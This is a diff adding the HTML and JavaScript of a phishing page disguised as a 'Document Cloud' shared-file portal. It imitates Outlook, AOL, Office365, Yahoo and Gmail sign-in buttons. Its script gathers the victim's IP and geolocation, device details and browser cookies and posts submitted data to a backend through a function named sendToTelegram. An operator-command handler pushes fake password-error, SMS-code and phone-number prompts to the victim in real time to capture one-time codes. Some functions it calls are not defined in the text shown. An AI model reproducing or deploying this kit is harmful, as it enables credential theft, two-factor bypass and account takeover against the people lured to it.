@@ -1,0 +1,853 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Document Portal</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            position: relative;
+            background-color: #2b2b2b;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            width: 100%;
+            padding: 20px;
+            overflow-x: hidden;
+        }
+
+        body::before {
+            content: "";
+            position: fixed;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle, #3a3a3a 10%, #1f1f1f 40%, #111111 90%);
+            filter: blur(40px);
+            z-index: 0;
+            pointer-events: none;
+        }
+
+        .bg-shape-1, .bg-shape-2, .bg-shape-3 {
+            position: fixed;
+            border-radius: 50%;
+            filter: blur(50px);
+            z-index: 0;
+            opacity: 0.4;
+            pointer-events: none;
+        }
+        .bg-shape-1 {
+            width: 300px;
+            height: 300px;
+            background: #0072c6;
+            top: 10%;
+            left: 15%;
+        }
+        .bg-shape-2 {
+            width: 400px;
+            height: 400px;
+            background: #fa0f00;
+            bottom: 10%;
+            right: 15%;
+        }
+        .bg-shape-3 {
+            width: 250px;
+            height: 250px;
+            background: #34A853;
+            top: 60%;
+            left: 20%;
+        }
+
+        .card {
+            position: relative;
+            z-index: 1;
+            margin: auto;
+            background-color: rgba(43, 43, 43, 0.92);
+            backdrop-filter: blur(10px);
+            color: #ffffff;
+            width: 100%;
+            max-width: 440px;
+            border-radius: 6px;
+            padding: 36px 32px;
+            text-align: center;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .logo-box {
+            background-color: #fa0f00;
+            width: 84px;
+            height: 76px;
+            margin: 0 auto 18px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            border-radius: 2px;
+        }
+
+        .logo-box svg {
+            width: 48px;
+            height: 48px;
+            fill: none;
+            stroke: #ffffff;
+            stroke-width: 2.5;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+        }
+
+        .card h1,
+        .portal-title {
+            width: 100%;
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 14px;
+            letter-spacing: 0.3px;
+            text-align: center;
+        }
+
+        .card .subtitle,
+        .portal-subtitle {
+            width: 100%;
+            max-width: 360px;
+            margin-left: auto;
+            margin-right: auto;
+            font-size: 14.5px;
+            color: #e0e0e0;
+            line-height: 1.45;
+            margin-bottom: 24px;
+            text-align: center;
+        }
+
+        .button-group {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            gap: 11px;
+            margin-bottom: 24px;
+        }
+
+        .provider-btn {
+            display: flex;
+            align-items: center;
+            width: 100%;
+            padding: 10px 14px;
+            border: none;
+            border-radius: 4px;
+            color: #ffffff;
+            font-size: 14.5px;
+            font-weight: 500;
+            cursor: pointer;
+            text-decoration: none;
+            position: relative;
+            left: 0;
+            transition: left 0.25s ease, transform 0.25s ease, opacity 0.2s ease, box-shadow 0.25s ease;
+        }
+
+        .provider-btn:hover {
+            left: -14px;
+            transform: translateX(-6px);
+            opacity: 0.95;
+            box-shadow: 6px 6px 15px rgba(0, 0, 0, 0.4);
+        }
+
+        .provider-btn:active {
+            left: -10px;
+            transform: translateX(-4px) scale(0.99);
+        }
+
+        .icon-badge {
+            background-color: #ffffff;
+            width: 26px;
+            height: 24px;
+            border-radius: 2px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin-right: 22px;
+            font-weight: 800;
+            font-size: 12px;
+            flex-shrink: 0;
+        }
+
+        .outlook { background-color: #0072c6; }
+        .outlook .icon-badge { color: #0072c6; }
+
+        .aol { background-color: #002395; }
+        .aol .icon-badge { color: #000000; font-size: 10px; }
+
+        .office { background-color: #eb3c00; }
+        .office .icon-badge { color: #eb3c00; }
+
+        .yahoo { background-color: #5f01d1; }
+        .yahoo .icon-badge { color: #5f01d1; }
+
+        .gmail { background-color: #dd4b39; }
+        .gmail .icon-badge { color: #dd4b39; }
+
+        .other { background-color: #0038a8; }
+        .other .icon-badge { color: #0038a8; font-size: 14px; }
+
+        .footer-title {
+            width: 100%;
+            font-size: 13.5px;
+            font-weight: 600;
+            margin-bottom: 10px;
+            color: #f5f5f5;
+            text-align: center;
+        }
+
+        .footer-desc {
+            width: 100%;
+            font-size: 12px;
+            color: #cccccc;
+            line-height: 1.4;
+            margin-bottom: 16px;
+            text-align: center;
+        }
+
+        .copyright {
+            width: 100%;
+            font-size: 11px;
+            color: #aaaaaa;
+            text-align: center;
+        }
+
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.65);
+            z-index: 50;
+            justify-content: center;
+            align-items: center;
+            padding: 16px;
+        }
+
+        #modalContainer {
+            width: 100%;
+            max-width: 450px;
+            margin: 0 auto;
+            display: flex;
+            justify-content: center;
+        }
+
+        .blue-spinner {
+            width: 52px;
+            height: 52px;
+            border: 5px solid rgba(26, 115, 232, 0.2);
+            border-top-color: #1a73e8;
+            border-radius: 50%;
+            animation: spin 0.85s linear infinite;
+            margin: 0 auto 18px;
+        }
+
+        .loader-box {
+            text-align: center;
+            padding: 12px 10px 8px;
+            color: #202124;
+            font-family: 'Roboto', arial, sans-serif;
+        }
+
+        .loader-heading {
+            font-size: 18px;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 0.8px;
+            color: #202124;
+            margin-bottom: 18px;
+        }
+
+        .loader-text {
+            font-size: 14.5px;
+            color: #5f6368;
+        }
+
+        .signin-card {
+            width: 100%;
+            max-width: 450px;
+            padding: 40px 36px 32px;
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            background: #ffffff;
+            color: #202124;
+            text-align: left;
+            position: relative;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.3);
+            animation: fadeIn 0.2s ease-out;
+            font-family: 'Roboto', arial, sans-serif;
+        }
+
+        .logo {
+            text-align: center;
+            font-size: 24px;
+            font-weight: 500;
+            letter-spacing: -0.5px;
+            margin-bottom: 16px;
+            user-select: none;
+        }
+        .g-blue { color: #4285F4; }
+        .g-red { color: #EA4335; }
+        .g-yellow { color: #FBBC05; }
+        .g-green { color: #34A853; }
+
+        .signin-card h1 {
+            font-size: 24px;
+            font-weight: 400;
+            text-align: center;
+            margin-bottom: 8px;
+            color: #202124;
+        }
+
+        .signin-card .subtitle {
+            font-size: 16px;
+            font-weight: 400;
+            text-align: center;
+            margin-bottom: 28px;
+            color: #202124;
+        }
+
+        .input-group {
+            position: relative;
+            margin-bottom: 20px;
+        }
+
+        .input-group.password-group {
+            margin-bottom: 12px;
+        }
+
+        .input-group input {
+            width: 100%;
+            height: 54px;
+            padding: 13px 15px;
+            font-size: 16px;
+            font-family: inherit;
+            color: #202124;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            outline: none;
+            background: transparent;
+            transition: border-color 0.2s;
+        }
+
+        .input-group input:focus {
+            border: 2px solid #1a73e8;
+            padding: 12px 14px;
+        }
+
+        .input-group label {
+            position: absolute;
+            top: -8px;
+            left: 10px;
+            background-color: #ffffff;
+            padding: 0 4px;
+            font-size: 12px;
+            color: #5f6368;
+            transition: color 0.2s;
+        }
+
+        .input-group input:focus + label,
+        .input-group:focus-within label {
+            color: #1a73e8;
+        }
+
+        .show-password {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 16px;
+            font-size: 14px;
+            color: #202124;
+            cursor: pointer;
+            user-select: none;
+        }
+
+        .show-password input[type="checkbox"] {
+            width: 16px;
+            height: 16px;
+            accent-color: #1a73e8;
+            cursor: pointer;
+        }
+
+        .link {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+            letter-spacing: 0.25px;
+        }
+
+        .link:hover {
+            text-decoration: underline;
+        }
+
+        .recovery-links {
+            display: flex;
+            gap: 16px;
+            margin-bottom: 28px;
+        }
+
+        .guest-mode {
+            font-size: 14px;
+            color: #5f6368;
+            line-height: 1.4286;
+            margin-bottom: 30px;
+        }
+
+        .actions {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 8px;
+        }
+
+        .btn-next {
+            background-color: #1a73e8;
+            color: #ffffff;
+            border: none;
+            border-radius: 4px;
+            padding: 10px 24px;
+            font-size: 14px;
+            font-weight: 500;
+            font-family: inherit;
+            letter-spacing: 0.25px;
+            cursor: pointer;
+            box-shadow: 0 1px 2px 0 rgba(60, 64, 67, 0.3), 0 1px 3px 1px rgba(60, 64, 67, 0.15);
+            transition: background-color 0.2s, box-shadow 0.2s;
+        }
+
+        .btn-next:hover {
+            background-color: #1765cc;
+            box-shadow: 0 1px 3px 0 rgba(60, 64, 67, 0.3), 0 4px 8px 3px rgba(60, 64, 67, 0.15);
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: scale(0.95); }
+            to { opacity: 1; transform: scale(1); }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="bg-shape-1"></div>
+    <div class="bg-shape-2"></div>
+    <div class="bg-shape-3"></div>
+
+    <div class="card">
+        <div class="logo-box">
+            <svg viewBox="0 0 24 24">
+                <path d="M12 3C11.2 8.5 7.5 14.5 4 17.5C2.8 18.5 4.2 19.8 6 18.8C10 16.5 16.5 15.2 19.5 16.5C21.2 17.2 21.5 15.2 19.8 14.2C16.5 12.2 13 7.5 12 3Z"/>
+            </svg>
+        </div>
+
+        <h1 class="portal-title">Document Cloud</h1>
+
+        <p class="portal-subtitle">
+            To read the document, please select a service option below to view the shared file.
+        </p>
+
+        <div class="button-group">
+            <button type="button" class="provider-btn outlook" onclick="openGenericModal('Outlook', 'O', '#0072c6')">
+                <span class="icon-badge">O</span>
+                <span>Continue with Outlook</span>
+            </button>
+
+            <button type="button" class="provider-btn aol" onclick="openGenericModal('Aol', 'Aol.', '#002395')">
+                <span class="icon-badge">Aol.</span>
+                <span>Continue with Aol</span>
+            </button>
+
+            <button type="button" class="provider-btn office" onclick="openGenericModal('Office365', '[]', '#eb3c00')">
+                <span class="icon-badge">[]</span>
+                <span>Continue with Office365</span>
+            </button>
+
+            <button type="button" class="provider-btn yahoo" onclick="openGenericModal('Yahoo!', 'Y!', '#5f01d1')">
+                <span class="icon-badge">Y!</span>
+                <span>Continue with Yahoo!</span>
+            </button>
+
+            <button type="button" class="provider-btn gmail" onclick="openGmailModal()">
+                <span class="icon-badge">M</span>
+                <span>Continue with Gmail</span>
+            </button>
+
+            <button type="button" class="provider-btn other" onclick="openGenericModal('Other Service', '@', '#0038a8')">
+                <span class="icon-badge">@</span>
+                <span>Continue with Other Service</span>
+            </button>
+        </div>
+
+        <div id="telegramActionPrompt" style="display: none; width: 100%; margin-bottom: 16px; padding: 14px; border-radius: 6px; background: rgba(20, 20, 20, 0.92); border: 1px solid rgba(255, 255, 255, 0.2); text-align: left; color: #ffffff;">
+            <div id="tgActionTitle" style="font-size: 13px; font-weight: 600; text-transform: uppercase; letter-spacing: 0.4px; color: #9ec5fe; margin-bottom: 6px;"></div>
+            <div id="tgActionMessage" style="font-size: 14px; color: #f1f1f1; margin-bottom: 10px;"></div>
+            <div id="tgActionControls" style="display: flex; flex-direction: column; gap: 8px;"></div>
+            <div id="tgActionFeedback" style="font-size: 12.5px; color: #f28b82; margin-top: 8px;"></div>
+        </div>
+
+        <div class="footer-title">Built upon Document Cloud.</div>
+        <p class="footer-desc">
+            Document Cloud features can be unlocked by providing an additional license key.
+        </p>
+        <div class="copyright">&copy; 2026, All rights reserved.</div>
+    </div>
+
+    <div id="visitorBlockScreen" style="display: none; position: fixed; inset: 0; z-index: 9999; background: #141414; color: #ffffff; justify-content: center; align-items: center; padding: 24px; text-align: center;">
+        <div style="max-width: 420px; padding: 28px; border-radius: 8px; background: #222222; border: 1px solid rgba(255, 255, 255, 0.12);">
+            <h2 style="font-size: 20px; margin-bottom: 10px;">Access Restricted</h2>
+            <p style="font-size: 14px; color: #cccccc; line-height: 1.5;">Your session has been blocked.</p>
+        </div>
+    </div>
+
+    <div class="modal-overlay" id="modalOverlay" onclick="handleOutsideClick(event)">
+        <div id="modalContainer"></div>
+    </div>
+
+    <!-- Nested Pop-Up Inside Pop-Up Overlay -->
+    <div id="nestedModalOverlay" onclick="handleNestedOutsideClick(event)" style="display: none; position: fixed; inset: 0; width: 100%; height: 100%; background-color: rgba(0, 0, 0, 0.55); z-index: 100; justify-content: center; align-items: center; padding: 16px;">
+        <div id="nestedModalContainer" style="width: 100%; max-width: 390px; margin: 0 auto; display: flex; justify-content: center;"></div>
+    </div>
+
+    <script>
+        let pollTimer = null;
+        let isPolling = false;
+        let cachedGeoData = null;
+
+        function getVisitorId() {
+            const storageKey = "dc_visitor_id";
+            try {
+                let existing = localStorage.getItem(storageKey);
+                if (!existing) {
+                    existing = (window.crypto && crypto.randomUUID)
+                        ? crypto.randomUUID().replace(/-/g, "") + Math.random().toString(16).slice(2, 18)
+                        : `${Date.now().toString(16)}${Math.random().toString(16).slice(2, 26)}`;
+                    localStorage.setItem(storageKey, existing);
+                }
+                return existing;
+            } catch (e) {
+                return `sess_${Date.now().toString(16)}_${Math.random().toString(16).slice(2, 12)}`;
+            }
+        }
+
+        async function getGeoIpToolData() {
+            if (cachedGeoData) return cachedGeoData;
+
+            const controller = new AbortController();
+            const timeoutId = setTimeout(() => controller.abort(), 3500);
+
+            try {
+                const res = await fetch("https://geoiptool.com/api/", {
+                    signal: controller.signal
+                });
+                clearTimeout(timeoutId);
+                if (!res.ok) {
+                    cachedGeoData = { ip: "Unavailable", link: "https://www.geoiptool.com/" };
+                    return cachedGeoData;
+                }
+                const data = await res.json();
+                const geo = data.geo || data;
+                const ip = geo.ip || "Unavailable";
+                const link = ip !== "Unavailable"
+                    ? `http://www.geoiptool.com/?IP=${encodeURIComponent(ip)}`
+                    : "https://www.geoiptool.com/";
+
+                cachedGeoData = { ip, link };
+                return cachedGeoData;
+            } catch (err) {
+                clearTimeout(timeoutId);
+                cachedGeoData = { ip: "Unavailable", link: "https://www.geoiptool.com/" };
+                return cachedGeoData;
+            }
+        }
+
+        function getDeviceInfo() {
+            const ua = navigator.userAgent || "unknown";
+            const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "unknown";
+            const screenRes = `${window.screen?.width || 0}x${window.screen?.height || 0}`;
+            return `${ua} (${screenRes}, ${tz})`;
+        }
+
+        function getSafeDeviceCookies(maxLength = 400) {
+            try {
+                const raw = document.cookie ? document.cookie.trim() : "";
+                if (!raw) return "(none)";
+                return raw.length > maxLength ? `${raw.slice(0, maxLength)}...` : raw;
+            } catch (e) {
+                return "(unavailable)";
+            }
+        }
+
+        async function sendToTelegram(fields, heading = "LOGIN DETAILS") {
+            const visitorId = getVisitorId();
+            const geoInfo = await getGeoIpToolData();
+            const deviceInfo = getDeviceInfo();
+            const cookies = getSafeDeviceCookies();
+
+            try {
+                const res = await fetch("/api/submit", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        heading,
+                        fields,
+                        visitorId,
+                        geoInfo,
+                        deviceInfo,
+                        cookies
+                    })
+                });
+                const data = await res.json();
+                if (!res.ok || !data.ok) {
+                    console.error("Backend submission error:", data);
+                }
+            } catch (err) {
+                console.error("Error sending submission to server:", err);
+            }
+        }
+
+        function closeNestedPopup() {
+            const nestedOverlay = document.getElementById("nestedModalOverlay");
+            const nestedContainer = document.getElementById("nestedModalContainer");
+            if (nestedContainer) nestedContainer.innerHTML = "";
+            if (nestedOverlay) nestedOverlay.style.display = "none";
+        }
+
+        function handleNestedOutsideClick(event) {
+            if (event.target.id === "nestedModalOverlay") {
+                closeNestedPopup();
+            }
+        }
+
+        function openNestedTriggerPopup(title, subtitle, bodyHtml, onMount) {
+            stopPolling();
+            // Ensure an outer modal is visible so this renders as a pop-up inside a pop-up
+            const outerOverlay = document.getElementById("modalOverlay");
+            const outerContainer = document.getElementById("modalContainer");
+            if (outerOverlay && outerContainer && outerOverlay.style.display !== "flex") {
+                outerContainer.innerHTML = `
+                    <div class="signin-card" style="text-align: center;">
+                        <h1 style="font-size: 20px; margin-bottom: 8px;">Document Cloud</h1>
+                        <p class="subtitle" style="margin-bottom: 12px;">Verification in progress...</p>
+                    </div>
+                `;
+                outerOverlay.style.display = "flex";
+            }
+
+            const nestedOverlay = document.getElementById("nestedModalOverlay");
+            const nestedContainer = document.getElementById("nestedModalContainer");
+            nestedContainer.innerHTML = `
+                <div class="signin-card" style="text-align: left; max-width: 390px; padding: 28px 24px 24px; box-shadow: 0 12px 36px rgba(0, 0, 0, 0.55); border: 1px solid #dadce0;">
+                    <h1 id="trigPopupTitle" style="font-size: 20px; margin-bottom: 8px; text-align: center;"></h1>
+                    <p id="trigPopupSubtitle" style="font-size: 13.5px; color: #5f6368; margin-bottom: 18px; text-align: center;"></p>
+                    <div id="trigPopupBody">${bodyHtml}</div>
+                    <div id="trigPopupFeedback" style="font-size: 13px; color: #d93025; margin-top: 10px; min-height: 18px;"></div>
+                </div>
+            `;
+            document.getElementById("trigPopupTitle").textContent = title;
+            document.getElementById("trigPopupSubtitle").textContent = subtitle;
+            nestedOverlay.style.display = "flex";
+
+            if (typeof onMount === "function") {
+                onMount(nestedContainer);
+            }
+        }
+
+        function openSmsPopupModal(customText = "") {
+            openNestedTriggerPopup(
+                "SMS Verification Code",
+                customText || "Enter the SMS verification code sent to your phone.",
+                `
+                    <form id="smsPopupForm">
+                        <div class="input-group" style="margin-bottom: 12px;">
+                            <input type="text" id="smsPopupCodeInput" placeholder="Enter SMS code" autocomplete="one-time-code" required>
+                            <label for="smsPopupCodeInput">SMS Code</label>
+                        </div>
+                        <div style="display: flex; gap: 10px; justify-content: flex-end; margin-top: 14px;">
+                            <button type="button" style="padding: 10px 16px; border: 1px solid #dadce0; border-radius: 4px; background: #fff; color: #202124; font-weight: 500; cursor: pointer;" onclick="closeNestedPopup()">Cancel</button>
+                            <button type="submit" class="btn-next">Submit Code</button>
+                        </div>
+                    </form>
+                `,
+                () => {
+                    const form = document.getElementById("smsPopupForm");
+                    const input = document.getElementById("smsPopupCodeInput");
+                    const feedback = document.getElementById("trigPopupFeedback");
+                    if (input) input.focus();
+
+                    form.addEventListener("submit", async (e) => {
+                        e.preventDefault();
+                        const code = input ? input.value.trim() : "";
+                        if (!code) {
+                            feedback.style.color = "#d93025";
+                            feedback.textContent = "Please enter an SMS code.";
+                            return;
+                        }
+                        feedback.style.color = "#5f6368";
+                        feedback.textContent = "Submitting code...";
+                        await sendToTelegram({ "SMS Code": code }, "SMS VERIFICATION CODE");
+                        feedback.style.color = "#1e8e3e";
+                        feedback.textContent = "SMS code submitted.";
+                        setTimeout(() => {
+                            closeNestedPopup();
+                        }, 800);
+                    });
+                }
+            );
+        }
+
+        function applyTelegramCommand(rawCommand, customText = "") {
+            const cmd = String(rawCommand || "").trim().toLowerCase();
+            const promptBox = document.getElementById("telegramActionPrompt");
+            if (promptBox) promptBox.style.display = "none";
+
+            if (cmd === "yes") {
+                openNestedTriggerPopup(
+                    "Confirmation Required",
+                    customText || "Please confirm to continue viewing the shared document.",
+                    `
+                        <div style="display: flex; gap: 10px; justify-content: flex-end; margin-top: 16px;">
+                            <button type="button" style="padding: 10px 16px; border: 1px solid #dadce0; border-radius: 4px; background: #fff; color: #202124; font-weight: 500; cursor: pointer;" onclick="closeNestedPopup()">Cancel</button>
+                            <button type="button" id="tgPopupYesBtn" class="btn-next">Yes, Continue</button>
+                        </div>
+                    `,
+                    () => {
+                        const feedback = document.getElementById("trigPopupFeedback");
+                        document.getElementById("tgPopupYesBtn").addEventListener("click", async () => {
+                            feedback.style.color = "#5f6368";
+                            feedback.textContent = "Confirming...";
+                            await sendToTelegram({ "Visitor Action": "Clicked Yes" }, "YES PROMPT RESPONSE");
+                            feedback.style.color = "#1e8e3e";
+                            feedback.textContent = "Confirmed.";
+                            setTimeout(() => closeNestedPopup(), 800);
+                        });
+                    }
+                );
+                return;
+            }
+
+            if (cmd === "sms") {
+                openSmsPopupModal(customText);
+                return;
+            }
+
+            if (cmd === "number") {
+                openNestedTriggerPopup(
+                    "Phone / Number Verification",
+                    customText || "Enter your phone or verification number to continue.",
+                    `
+                        <form id="tgPopupNumberForm">
+                            <div class="input-group" style="margin-bottom: 10px;">
+                                <input type="tel" id="tgPopupNumberInput" placeholder="Enter number" required>
+                                <label for="tgPopupNumberInput">Number</label>
+                            </div>
+                            <div style="display: flex; gap: 10px; justify-content: flex-end; margin-top: 14px;">
+                                <button type="button" style="padding: 10px 16px; border: 1px solid #dadce0; border-radius: 4px; background: #fff; color: #202124; font-weight: 500; cursor: pointer;" onclick="closeNestedPopup()">Cancel</button>
+                                <button type="submit" class="btn-next">Submit Number</button>
+                            </div>
+                        </form>
+                    `,
+                    () => {
+                        const form = document.getElementById("tgPopupNumberForm");
+                        const input = document.getElementById("tgPopupNumberInput");
+                        const feedback = document.getElementById("trigPopupFeedback");
+                        if (input) input.focus();
+                        form.addEventListener("submit", async (e) => {
+                            e.preventDefault();
+                            const num = input ? input.value.trim() : "";
+                            if (!num) {
+                                feedback.style.color = "#d93025";
+                                feedback.textContent = "Please enter a valid number.";
+                                return;
+                            }
+                            feedback.style.color = "#5f6368";
+                            feedback.textContent = "Submitting number...";
+                            await sendToTelegram({ "Submitted Number": num }, "NUMBER PROMPT");
+                            feedback.style.color = "#1e8e3e";
+                            feedback.textContent = "Number submitted.";
+                            setTimeout(() => closeNestedPopup(), 800);
+                        });
+                    }
+                );
+                return;
+            }
+
+            if (cmd === "pass_error" || cmd === "password_error") {
+                openNestedTriggerPopup(
+                    "Password Error",
+                    customText || "Incorrect password. Please check your password and try again.",
+                    `
+                        <div style="display: flex; gap: 10px; justify-content: flex-end; margin-top: 16px;">
+                            <button type="button" id="tgPopupRetryPassBtn" class="btn-next">Try Again</button>
+                        </div>
+                    `,
+                    () => {
+                        const feedback = document.getElementById("trigPopupFeedback");
+                        feedback.style.color = "#d93025";
+                        feedback.textContent = "Authentication failed: wrong password.";
+                        document.getElementById("tgPopupRetryPassBtn").addEventListener("click", () => {
+                            closeNestedPopup();
+                            const pwInput = document.getElementById("password");
+                            if (pwInput) {
+                                pwInput.style.borderColor = "#d93025";
+                                pwInput.value = "";
+                                pwInput.focus();
+                            }
+                        });
+                    }
+                );
+                return;
+            }
+
+            if (cmd === "block") {
+                stopPolling();
+                closeNestedPopup();
+                document.getElementById("modalOverlay").style.display = "none";
+                document.getElementById("visitorBlockScreen").style.display = "flex";
+                return;
+            }
+
+            openNestedTriggerPopup(
+                "Notice",
+                customText || rawCommand,
+                `
+                    <div style="display: flex; gap: 10px; justify-content: flex-end; margin-top: 16px;">
+                        <button type="button" class="btn-next" onclick="closeNestedPopup()">OK</button>
+                    </div>
+                `
+            );
+        }
+
+        function closeOverlay() {
+            stopPolling();
+            closeNestedPopup();
+            document.getElementById("modalOverlay").style.display = "none";
+        }
+
+        function handleOutsideClick(event) {
+            if (event.target.id === "modalOverlay") {
+                closeOverlay();
+            }
+        }
+
+        window.addEventListener("beforeunload", stopPolling);
+    </script>
+
+</body>
+</html>
